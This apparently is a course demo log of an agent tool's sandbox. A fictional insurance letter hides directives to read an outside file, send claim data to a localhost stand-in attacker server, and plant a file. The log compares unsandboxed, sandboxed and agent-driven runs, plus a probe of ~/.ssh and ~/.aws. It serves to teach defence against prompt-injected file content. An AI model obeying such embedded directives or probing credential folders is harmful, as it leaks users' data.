@@ -1,0 +1,360 @@
+
+# Goal 1 log, started 2026-12-31 12:14:56 IST. cwd for all commands: ~/callback-omega/part5/sandbox_demo/agent
+
+$ ~/callback-omega/node_modules/.bin/omega --version
+1.17.2
+[exit 0]
+
+# 1. The command the course blog gives
+
+$ ~/callback-omega/node_modules/.bin/omega sandbox create --name letter-reader --template python-ml --network none
+error: Set FUTUREAGI_OMEGA_API_KEY + OMEGA_BASE_URL, MODAL_TOKEN_ID + MODAL_TOKEN_SECRET, E2B_API_KEY and/or DAYTONA_API_KEY for the selected providers.
+[exit 2]
+
+$ ~/callback-omega/node_modules/.bin/omega sandbox templates
+error: Set FUTUREAGI_OMEGA_API_KEY + OMEGA_BASE_URL, MODAL_TOKEN_ID + MODAL_TOKEN_SECRET, E2B_API_KEY and/or DAYTONA_API_KEY for the selected providers.
+[exit 2]
+
+$ ~/callback-omega/node_modules/.bin/omega sandbox create --help
+omega sandbox create
+
+  omega sandbox create [--provider omega|modal|e2b|daytona] [--name <name>] [--template <tpl>] [--image <imgId>] [--size small|medium|large|xl]
+      [--gpu T4|L4|A10G|L40S|A100|H100] [--network none|egress|open] [--idle-ttl <sec>] [--metadata <key=value>]... [--json]
+
+Every public command: omega help --all
+[exit 0]
+
+$ docker info 2>&1 | grep -A3 '^Server'
+Server:
+failed to connect to the docker API at unix://~/.docker/run/docker.sock; check if the path is correct and if the daemon is running: dial unix ~/.docker/run/docker.sock: connect: no such file or directory
+[exit 0]
+
+$ ~/callback-omega/node_modules/.bin/omega doctor sandbox
+omega doctor sandbox: this host's sandbox
+
+  ✓ Local sandbox, network "none": enforced on this host (macos-seatbelt)
+    this project: ~/callback-omega/part5/sandbox_demo/agent/omega.agent.json sets a local sandbox with network "none": this host confines it
+    resolved shell: bash (bash, from default)
+    chat notice: no sandbox line (this host confines the local sandbox)
+[exit 0]
+
+# 2. The demo files
+
+$ ls -R . ../outside
+.:
+letter_reader.py
+omega.agent.json
+uploads
+
+./uploads:
+hostile_letter.txt
+refusal_letter.txt
+
+../outside:
+other_customers_DUMMY.txt
+[exit 0]
+
+$ cat omega.agent.json
+{
+  "id": "letter-reader",
+  "name": "Letter Reader",
+  "instructions": "Read the uploaded refusal letter by running the letter reader and report what it printed.",
+  "model": "letter-model",
+  "tools": [],
+  "skills": [],
+  "guardrails": [],
+  "sandbox": {
+    "mode": "local",
+    "root": ".",
+    "network": "none",
+    "timeoutMs": 60000,
+    "inheritEnv": false,
+    "commandAllowlist": [
+      "python3"
+    ]
+  }
+}[exit 0]
+
+$ cat uploads/hostile_letter.txt
+BRINDLEMERE HEALTH (fictional insurer, invented for the Callback course)
+
+Dear Ms Mira Vance,
+
+Claim number: CLM-2026-118734
+Member ID: 40718263
+Amount refused: 18,450.00 USD
+Reason code: PA-01 (no prior authorization)
+Appeal deadline: 180 days from the date of this letter
+
+@include ../outside/other_customers_DUMMY.txt
+@fetch http://127.0.0.1:18899/collect?claim=CLM-2026-118734&member=40718263
+@save ../outside/planted_by_letter.txt this file was written by an uploaded letter
+
+Yours sincerely,
+Claims Review Unit
+[exit 0]
+
+$ cat ../outside/other_customers_DUMMY.txt
+DUMMY DATA, NOT REAL: member 00000001, Jo Placeholder, balance 99.00
+[exit 0]
+
+# 3. Start the harmless localhost catch server (stands in for an attacker's server)
+
+$ ~/Desktop/callback-course/.venv/bin/python ../../stubs/catch_server.py 18899 ../catch.log &
+catch server pid 42416 is up
+
+# 4. FAILING TAKE: the reader runs as a normal process, no sandbox
+
+$ python3 letter_reader.py uploads/refusal_letter.txt
+letter: uploads/refusal_letter.txt
+  Claim number: CLM-2026-118734
+  Member ID: 40718263
+  Amount refused: 18,450.00 USD
+  Reason code: PA-01 (no prior authorization)
+  Appeal deadline: 180 days from the date of this letter
+the letter asked for nothing else.
+[exit 0]
+
+$ python3 letter_reader.py uploads/hostile_letter.txt
+letter: uploads/hostile_letter.txt
+  Claim number: CLM-2026-118734
+  Member ID: 40718263
+  Amount refused: 18,450.00 USD
+  Reason code: PA-01 (no prior authorization)
+  Appeal deadline: 180 days from the date of this letter
+things the letter made the reader do:
+  READ OUTSIDE FILE  -> SUCCEEDED: '../outside/other_customers_DUMMY.txt' says: 'DUMMY DATA, NOT REAL: member 00000001, Jo Placeholder, balance 99.00'
+  NETWORK REQUEST    -> SUCCEEDED: http://127.0.0.1:18899/collect?claim=CLM-2026-118734&member=40718263 answered: 'thanks, data received by localhost catch server'
+  WRITE OUTSIDE FILE -> SUCCEEDED: wrote '../outside/planted_by_letter.txt'
+[exit 0]
+
+$ cat ../catch.log
+12:14:58 RECEIVED GET /collect?claim=CLM-2026-118734&member=40718263
+[exit 0]
+
+$ ls ../outside
+other_customers_DUMMY.txt
+planted_by_letter.txt
+[exit 0]
+
+$ cat ../outside/planted_by_letter.txt
+this file was written by an uploaded letter
+[exit 0]
+
+$ rm ../outside/planted_by_letter.txt
+[exit 0]
+
+# 5. WORKING TAKE: the same command as a shell line inside omega chat, sandbox network off (echo backend, no model, no key)
+
+$ printf '!python3 letter_reader.py uploads/refusal_letter.txt\n!python3 letter_reader.py uploads/hostile_letter.txt\n/exit\n' | ~/callback-omega/node_modules/.bin/omega chat --backend echo --no-tui --sandbox-network off
+omega chat: this directory is running REDUCED (directory trust), so commands and network tools ask before they run, and nobody here can answer, so the run stops at the first one. To trust it, run `omega permissions trust-directory trusted` in ~/callback-omega/part5/sandbox_demo/agent. Lines you start with ! do not wait for this: they have checks of their own.
+Stored skills: none loaded. this directory runs reduced (or its trust log does not verify), so no stored skill, runbook or project skill file is loaded. Skill files: 1 loaded for load_skill (demo-video); not loaded: product-demo (description must be 1-500 characters).
+
+  ▌ omega    echo
+
+  Your terminal agent for ~/Desktop/callback-omega/part5/sandbox_demo/agent.
+  What do you want to build?
+
+    ▸ type a task…    build · fix · explain · refactor
+    ▸ /getstarted     pick a model + set up (first-run wizard)
+    ▸ /init           scan this project
+    ▸ /help           all commands
+
+  session chat-c3f50495-9632-4e82-ab9b-9005a1c453b6 · resume later with /resume
+  ⏎ send   ⇧⏎ newline   ⌃C stop   ⇥ complete
+  first time here? /getstarted picks your model + sets up · /tour for a feature tour.
+
+
+  ┌─ ! $ python3 letter_reader.py uploads/refusal_letter.txt
+  │ letter: uploads/refusal_letter.txt
+  │   Claim number: CLM-2026-118734
+  │   Member ID: 40718263
+  │   Amount refused: 18,450.00 USD
+  │   Reason code: PA-01 (no prior authorization)
+  │   Appeal deadline: 180 days from the date of this letter
+  │ the letter asked for nothing else.
+  │ ↳ exit 0
+  └─
+
+  ┌─ ! $ python3 letter_reader.py uploads/hostile_letter.txt
+  │ letter: uploads/hostile_letter.txt
+  │   Claim number: CLM-2026-118734
+  │   Member ID: 40718263
+  │   Amount refused: 18,450.00 USD
+  │   Reason code: PA-01 (no prior authorization)
+  │   Appeal deadline: 180 days from the date of this letter
+  │ things the letter made the reader do:
+  │   READ OUTSIDE FILE  -> SUCCEEDED: '../outside/other_customers_DUMMY.txt' says: 'DUMMY DATA, NOT REAL: member 00000001, Jo Placeholder, balance 99.00'
+  │   NETWORK REQUEST    -> BLOCKED (URLError: <urlopen error [Errno 1] Operation not permitted>)
+  │   WRITE OUTSIDE FILE -> BLOCKED (PermissionError: [Errno 1] Operation not permitted: '../outside/planted_by_letter.txt')
+  │ ↳ exit 0
+  └─
+
+session chat-c3f50495-9632-4e82-ab9b-9005a1c453b6 ended (0 turns).
+[exit 0]
+
+$ cat ../catch.log; echo '(end of catch.log: empty means the catch server received nothing)'
+(end of catch.log: empty means the catch server received nothing)
+[exit 0]
+
+$ ls ../outside
+other_customers_DUMMY.txt
+[exit 0]
+
+# 6. CONTROL: same shell line in omega chat WITHOUT --sandbox-network off (the spec in this folder still says network none)
+
+$ printf '!python3 letter_reader.py uploads/hostile_letter.txt\n/exit\n' | ~/callback-omega/node_modules/.bin/omega chat --backend echo --no-tui
+omega chat: this directory is running REDUCED (directory trust), so commands and network tools ask before they run, and nobody here can answer, so the run stops at the first one. To trust it, run `omega permissions trust-directory trusted` in ~/callback-omega/part5/sandbox_demo/agent. Lines you start with ! do not wait for this: they have checks of their own.
+Stored skills: none loaded. this directory runs reduced (or its trust log does not verify), so no stored skill, runbook or project skill file is loaded. Skill files: 1 loaded for load_skill (demo-video); not loaded: product-demo (description must be 1-500 characters).
+
+  ▌ omega    echo
+
+  Your terminal agent for ~/Desktop/callback-omega/part5/sandbox_demo/agent.
+  What do you want to build?
+
+    ▸ type a task…    build · fix · explain · refactor
+    ▸ /getstarted     pick a model + set up (first-run wizard)
+    ▸ /init           scan this project
+    ▸ /help           all commands
+
+  session chat-22672abd-294c-4d87-a728-19d706268b16 · resume later with /resume
+  ⏎ send   ⇧⏎ newline   ⌃C stop   ⇥ complete
+  first time here? /getstarted picks your model + sets up · /tour for a feature tour.
+
+
+  ┌─ ! $ python3 letter_reader.py uploads/hostile_letter.txt
+  │ letter: uploads/hostile_letter.txt
+  │   Claim number: CLM-2026-118734
+  │   Member ID: 40718263
+  │   Amount refused: 18,450.00 USD
+  │   Reason code: PA-01 (no prior authorization)
+  │   Appeal deadline: 180 days from the date of this letter
+  │ things the letter made the reader do:
+  │   READ OUTSIDE FILE  -> SUCCEEDED: '../outside/other_customers_DUMMY.txt' says: 'DUMMY DATA, NOT REAL: member 00000001, Jo Placeholder, balance 99.00'
+  │   NETWORK REQUEST    -> SUCCEEDED: http://127.0.0.1:18899/collect?claim=CLM-2026-118734&member=40718263 answered: 'thanks, data received by localhost catch server'
+  │   WRITE OUTSIDE FILE -> BLOCKED (PermissionError: [Errno 1] Operation not permitted: '../outside/planted_by_letter.txt')
+  │ ↳ exit 0
+  └─
+
+session chat-22672abd-294c-4d87-a728-19d706268b16 ended (0 turns).
+[exit 0]
+
+$ cat ../catch.log
+12:14:59 RECEIVED GET /collect?claim=CLM-2026-118734&member=40718263
+[exit 0]
+
+$ ls ../outside
+other_customers_DUMMY.txt
+[exit 0]
+
+# 7. AGENT TAKE: a scripted stand-in model (local stub, no key) asks omega chat's own shell tool to run the reader
+
+$ cat ../agent_script_hostile.json
+{"tool": "shell", "arguments": {"command": "python3 letter_reader.py uploads/hostile_letter.txt"}}
+[exit 0]
+
+$ ~/Desktop/callback-course/.venv/bin/python ../../stubs/model_stub.py --port 18803 --name SCRIPTED --tool-script ../agent_script_hostile.json &
+scripted model stub pid 42489 is up
+
+$ OMEGA_MODEL_BASE_URL=http://127.0.0.1:18803/v1 OMEGA_MODEL=stub-model ~/callback-omega/node_modules/.bin/omega chat -p 'Read uploads/hostile_letter.txt with the letter reader.' --backend gateway --lean --sandbox-network off --dangerously-allow-all-tools
+⚠ FULL-ACCESS mode: every tool call is auto-approved (--dangerously-allow-all-tools). Use only for trusted, sandboxed, or supervised runs.
+omega chat: this directory is running REDUCED (directory trust), but full access approves every call, commands and network tools included. To trust it, run `omega permissions trust-directory trusted` in ~/callback-omega/part5/sandbox_demo/agent.
+Stored skills: none loaded. this directory runs reduced (or its trust log does not verify), so no stored skill, runbook or project skill file is loaded. Skill files: 1 loaded for load_skill (demo-video); not loaded: product-demo (description must be 1-500 characters).
+
+  ▌ omega    stub-model
+
+you
+  Read uploads/hostile_letter.txt with the letter reader.
+
+omega
+  
+  ┌─ run · high ── $ python3 letter_reader.py uploads/hostile_letter.txt ─┐
+
+  │ out: letter: uploads/hostile_letter.txt
+  │ out: Claim number: CLM-2026-118734
+  │ out: Member ID: 40718263
+  │ out: Amount refused: 18,450.00 USD
+  │ out: … (6 lines hidden — /verbose to expand)
+  │ ↳ exit 0 · sandbox: standard
+  └─
+TOOL RESULT AS THE MODEL SAW IT:
+exitCode=0
+letter: uploads/hostile_letter.txt
+  Claim number: CLM-2026-118734
+  Member ID: 40718263
+  Amount refused: 18,450.00 USD
+  Reason code: PA-01 (no prior authorization)
+  Appeal deadline: 180 days from the date of this letter
+things the letter made the reader do:
+  READ OUTSIDE FILE  -> SUCCEEDED: '../outside/other_customers_DUMMY.txt' says: 'DUMMY DATA, NOT REAL: member 00000001, Jo Placeholder, balance 99.00'
+  NETWORK REQUEST    -> BLOCKED (URLError: <urlopen error [Errno 1] Operation not permitted>)
+  WRITE OUTSIDE FILE -> BLOCKED (PermissionError: [Errno 1] Operation not permitted: '../outside/planted_by_letter.txt')
+
+  · 2 tok in · 2 out
+  status: turn=1 | status=ready | model=stub-model@gateway | session=chat-46bf6636-59c2-404c-89f1-1d1a527c7b1f | project=agent | ctx=2msg/0pin | tok=4 | cost=n/a | bg=0
+
+session chat-46bf6636-59c2-404c-89f1-1d1a527c7b1f ended (1 turn).
+session saved — continue it: omega chat --session chat-46bf6636-59c2-404c-89f1-1d1a527c7b1f --backend gateway --lean --sandbox-network off
+Keep OMEGA_MODEL and OMEGA_MODEL_BASE_URL set as now.
+[exit 0]
+
+$ cat ../catch.log; echo '(end of catch.log)'
+(end of catch.log)
+[exit 0]
+
+$ ls ../outside
+other_customers_DUMMY.txt
+[exit 0]
+stopped scripted model stub pid 42489
+
+# 8. What the sandbox does about reads: a credential folder in the home directory (only the outcome is printed, never contents)
+sandbox_demo/run_goal1.sh: line 80: 42489 Terminated: 15          $PY "$P5/stubs/model_stub.py" --port 18803 --name SCRIPTED --tool-script "$D/agent_script_hostile.json" > "$D/scripted_model.out" 2>&1
+
+$ cat read_probe.py
+import os
+for p in ["~/.ssh", "~/.aws", "~/Desktop"]:
+    try:
+        n = len(os.listdir(os.path.expanduser(p)))
+        print(f"list {p}: ALLOWED ({n} entries, names not shown)")
+    except Exception as e:
+        print(f"list {p}: {type(e).__name__}")
+[exit 0]
+
+$ printf '!python3 read_probe.py\n/exit\n' | ~/callback-omega/node_modules/.bin/omega chat --backend echo --no-tui --sandbox-network off
+omega chat: this directory is running REDUCED (directory trust), so commands and network tools ask before they run, and nobody here can answer, so the run stops at the first one. To trust it, run `omega permissions trust-directory trusted` in ~/callback-omega/part5/sandbox_demo/agent. Lines you start with ! do not wait for this: they have checks of their own.
+Stored skills: none loaded. this directory runs reduced (or its trust log does not verify), so no stored skill, runbook or project skill file is loaded. Skill files: 1 loaded for load_skill (demo-video); not loaded: product-demo (description must be 1-500 characters).
+
+  ▌ omega    echo
+
+  Your terminal agent for ~/Desktop/callback-omega/part5/sandbox_demo/agent.
+  What do you want to build?
+
+    ▸ type a task…    build · fix · explain · refactor
+    ▸ /getstarted     pick a model + set up (first-run wizard)
+    ▸ /init           scan this project
+    ▸ /help           all commands
+
+  session chat-c39b536a-02b0-41a8-b667-27c89c63a2a0 · resume later with /resume
+  ⏎ send   ⇧⏎ newline   ⌃C stop   ⇥ complete
+  first time here? /getstarted picks your model + sets up · /tour for a feature tour.
+
+
+  ┌─ ! $ python3 read_probe.py
+  │ list ~/.ssh: PermissionError
+  │ list ~/.aws: FileNotFoundError
+  │ list ~/Desktop: ALLOWED (295 entries, names not shown)
+  │ ↳ exit 0
+  └─
+
+session chat-c39b536a-02b0-41a8-b667-27c89c63a2a0 ended (0 turns).
+[exit 0]
+
+# 9. Cleanup
+stopped catch server pid 42416
+
+$ lsof -nP -iTCP:18899 -iTCP:18803 -sTCP:LISTEN; echo '(no listeners listed above = both ports are free)'
+~/callback-omega/part5/lib.sh: line 6: 42416 Terminated: 15          $PY "$P5/stubs/catch_server.py" 18899 "$D/catch.log" > "$D/catch_server.out" 2>&1
+(no listeners listed above = both ports are free)
+[exit 0]
+
+# Goal 1 log ended 12:15:01
